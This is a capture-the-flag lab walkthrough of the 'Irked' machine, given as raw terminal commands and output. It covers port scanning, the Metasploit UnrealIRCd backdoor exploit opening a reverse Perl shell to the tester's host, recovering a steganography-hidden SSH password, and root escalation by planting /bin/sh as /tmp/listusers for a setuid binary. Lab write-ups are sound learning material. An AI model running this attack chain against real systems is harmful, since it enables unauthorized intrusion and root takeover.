@@ -1,0 +1,278 @@
+----------
+Irked.htb
+----------
+
+
+sudo nmap 10.129.1.99 -sCVS -p- --min-rate 5000
+...
+PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 6.7p1 Debian 5+deb8u4 (protocol 2.0)
+| ssh-hostkey:
+|   1024 6a:5d:f5:bd:cf:83:78:b6:75:31:9b:dc:79:c5:fd:ad (DSA)
+|   2048 75:2e:66:bf:b9:3c:cc:f7:7e:84:8a:8b:f0:81:02:33 (RSA)
+|   256 c8:a3:a2:5e:34:9a:c4:9b:90:53:f7:50:bf:ea:25:3b (ECDSA)
+|_  256 8d:1b:43:c7:d0:1a:4c:05:cf:82:ed:c1:01:63:a2:0c (ED25519)
+80/tcp    open  http    Apache httpd 2.4.10 ((Debian))
+|_http-server-header: Apache/2.4.10 (Debian)
+|_http-title: Site doesn't have a title (text/html).
+111/tcp   open  rpcbind 2-4 (RPC #100000)
+| rpcinfo:
+|   program version    port/proto  service
+|   100000  2,3,4        111/tcp   rpcbind
+|   100000  2,3,4        111/udp   rpcbind
+|   100000  3,4          111/tcp6  rpcbind
+|   100000  3,4          111/udp6  rpcbind
+|   100024  1          39819/udp   status
+|   100024  1          40298/udp6  status
+|   100024  1          44801/tcp6  status
+|_  100024  1          54795/tcp   status
+6697/tcp  open  irc     UnrealIRCd
+8067/tcp  open  irc     UnrealIRCd
+54795/tcp open  status  1 (RPC #100024)
+65534/tcp open  irc     UnrealIRCd
+Service Info: Host: irked.htb; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+...
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+msfconsole -q
+[msf](Jobs:0 Agents:0) >> search UnrealIRCd
+
+Matching Modules
+================
+
+   #  Name                                        Disclosure Date  Rank       Check  Description
+   -  ----                                        ---------------  ----       -----  -----------
+   0  exploit/unix/irc/unreal_ircd_3281_backdoor  2010-06-12       excellent  No     UnrealIRCD 3.2.8.1 Backdoor Command Execution
+
+
+Interact with a module by name or index. For example info 0, use 0 or use exploit/unix/irc/unreal_ircd_3281_backdoor
+
+[msf](Jobs:0 Agents:0) >> use 0
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> show options
+
+Module options (exploit/unix/irc/unreal_ircd_3281_backdoor):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   CHOST                     no        The local client address
+   CPORT                     no        The local client port
+   Proxies                   no        A proxy chain of format type:host:port[,type:host:port][...]. Supported proxies: sapni, socks4, http, socks5, socks5h
+   RHOSTS                    yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.html
+   RPORT    6667             yes       The target port (TCP)
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic Target
+
+
+
+View the full module info with the info, or info -d command.
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> set RHOSTS 10.129.1.99
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> set RPORT 8067
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> show payloads
+
+Compatible Payloads
+===================
+
+   #   Name                                        Disclosure Date  Rank    Check  Description
+   -   ----                                        ---------------  ----    -----  -----------
+   0   payload/cmd/unix/adduser                    .                normal  No     Add user with useradd
+   1   payload/cmd/unix/bind_perl                  .                normal  No     Unix Command Shell, Bind TCP (via Perl)
+   2   payload/cmd/unix/bind_perl_ipv6             .                normal  No     Unix Command Shell, Bind TCP (via perl) IPv6
+   3   payload/cmd/unix/bind_ruby                  .                normal  No     Unix Command Shell, Bind TCP (via Ruby)
+   4   payload/cmd/unix/bind_ruby_ipv6             .                normal  No     Unix Command Shell, Bind TCP (via Ruby) IPv6
+   5   payload/cmd/unix/generic                    .                normal  No     Unix Command, Generic Command Execution
+   6   payload/cmd/unix/reverse                    .                normal  No     Unix Command Shell, Double Reverse TCP (telnet)
+   7   payload/cmd/unix/reverse_bash_telnet_ssl    .                normal  No     Unix Command Shell, Reverse TCP SSL (telnet)
+   8   payload/cmd/unix/reverse_perl               .                normal  No     Unix Command Shell, Reverse TCP (via Perl)
+   9   payload/cmd/unix/reverse_perl_ssl           .                normal  No     Unix Command Shell, Reverse TCP SSL (via perl)
+   10  payload/cmd/unix/reverse_ruby               .                normal  No     Unix Command Shell, Reverse TCP (via Ruby)
+   11  payload/cmd/unix/reverse_ruby_ssl           .                normal  No     Unix Command Shell, Reverse TCP SSL (via Ruby)
+   12  payload/cmd/unix/reverse_ssl_double_telnet  .                normal  No     Unix Command Shell, Double Reverse TCP SSL (telnet)
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> set payload 8
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> run
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> set LHOST 10.10.14.85
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+[msf](Jobs:0 Agents:0) exploit(unix/irc/unreal_ircd_3281_backdoor) >> run
+[*] Started reverse TCP handler on 10.10.14.85:4444
+[*] 10.129.1.99:8067 - Connected to 10.129.1.99:8067...
+    :irked.htb NOTICE AUTH :*** Looking up your hostname...
+[*] 10.129.1.99:8067 - Sending backdoor command...
+[*] Command shell session 1 opened (10.10.14.85:4444 -> 10.129.1.99:41546) at 2026-12-11 07:25:15 -0500
+
+id
+uid=1001(ircd) gid=1001(ircd) groups=1001(ircd)
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+python -c "import pty;pty.spawn('/bin/bash')"
+
+ircd@irked:~/Unreal3.2$
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+cat /home/djmardov/Documents/.backup
+
+Super elite steg backup pw
+UPupDOWNdownLRlrBAbaSSss
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+wget http://10.129.1.99/irked.jpg
+
+--2026-12-11 08:20:52--  http://10.129.1.99/irked.jpg
+Connecting to 10.129.1.99:80... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 34697 (34K) [image/jpeg]
+Saving to: ‘irked.jpg’
+
+irked.jpg                   100%[===========================================================================>]  33.88K  --.-KB/s    in 0.008s
+
+2026-12-11 08:20:52 (4.39 MB/s) - ‘irked.jpg’ saved [34697/34697]
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+steghide extract -p UPupDOWNdownLRlrBAbaSSss -sf irked.jpg
+
+wrote extracted data to "pass.txt".
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+cat pass.txt
+
+Kab6h+m+bbp2J:HG
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+ssh djmardov@10.129.1.99
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ cat user.txt
+
+e7b022265e6f006f056be850569e6c17
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+find / - type f -perm -4000 2>/dev/null
+
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/policykit-1/polkit-agent-helper-1
+/usr/lib/openssh/ssh-keysign
+/usr/lib/spice-gtk/spice-client-glib-usb-acl-helper
+/usr/sbin/exim4
+/usr/sbin/pppd
+/usr/bin/chsh
+/usr/bin/procmail
+/usr/bin/gpasswd
+/usr/bin/newgrp
+/usr/bin/at
+/usr/bin/pkexec
+/usr/bin/X
+/usr/bin/passwd
+/usr/bin/chfn
+/usr/bin/viewuser
+/sbin/mount.nfs
+/bin/su
+/bin/mount
+/bin/fusermount
+/bin/ntfs-3g
+/bin/umount
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+ls -la /usr/bin/viewuser
+-rwsr-xr-x 1 root root 7328 May 16  2018 /usr/bin/viewuser
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ file /usr/bin/viewuser
+/usr/bin/viewuser: setuid ELF 32-bit LSB shared object, Intel 80386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, for GNU/Linux 3.2.0, BuildID[sha1]=69ba4bc75bf72037f1ec492bc4cde2550eeac4bb, not stripped
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+/usr/bin/viewuser
+
+This application is being devleoped to set and test user permissions
+It is still being actively developed
+(unknown) :0           2026-12-11 06:41 (:0)
+djmardov pts/0        2026-12-11 08:26 (10.10.14.85)
+sh: 1: /tmp/listusers: not found
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+scp djmardov@10.129.1.99:/usr/bin/viewuser viewuser
+djmardov@10.129.1.99's password:
+viewuser                                                                                                        100% 7328   451.3KB/s   00:00
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+ltrace ./viewuser
+
+__libc_start_main(["./viewuser"] <unfinished ...>
+puts("This application is being devleo"...This application is being devleoped to set and test user permissions) = 69
+puts("It is still being actively devel"...It is still being actively developed) = 37
+system("who" scandice sshd pts/0   2026-12-11 04:08 (37.57.18.251)
+lightdm  seat0        2026-12-11 03:50 (:0)
+ <no return ...>
+--- SIGCHLD (Child exited) ---
+<... system resumed> ) = 0
+setuid(0) = -1
+system("/tmp/listusers"sh: 1: /tmp/listusers: not found
+ <no return ...>
+--- SIGCHLD (Child exited) ---
+<... system resumed> ) = 32512
++++ exited (status 0) +++
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ ls -la /usr/bin/viewuser
+-rwsr-xr-x 1 root root 7328 May 16  2018 /usr/bin/viewuser
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ file /usr/bin/viewuser
+/usr/bin/viewuser: setuid ELF 32-bit LSB shared object, Intel 80386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, for GNU/Linux 3.2.0, BuildID[sha1]=69ba4bc75bf72037f1ec492bc4cde2550eeac4bb, not stripped
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ /usr/bin/viewuser
+This application is being devleoped to set and test user permissions
+It is still being actively developed
+(unknown) :0           2026-12-11 06:41 (:0)
+djmardov pts/0        2026-12-11 08:26 (10.10.14.85)
+sh: 1: /tmp/listusers: not found
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ printf '/bin/sh' > /tmp/listusers
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ chmod a+x /tmp/listusers
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+djmardov@irked:~$ /usr/bin/viewuser
+
+This application is being devleoped to set and test user permissions
+It is still being actively developed
+(unknown) :0           2026-12-11 06:41 (:0)
+djmardov pts/0        2026-12-11 08:26 (10.10.14.85)
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+# cat /root/root.txt
+402eedd546a84346dd00848da8743dcd
+---------------------------------------------------------------------------------------------------------------------------------------------
+
+
+
+
+
+
+
+
+
+
+
+
+
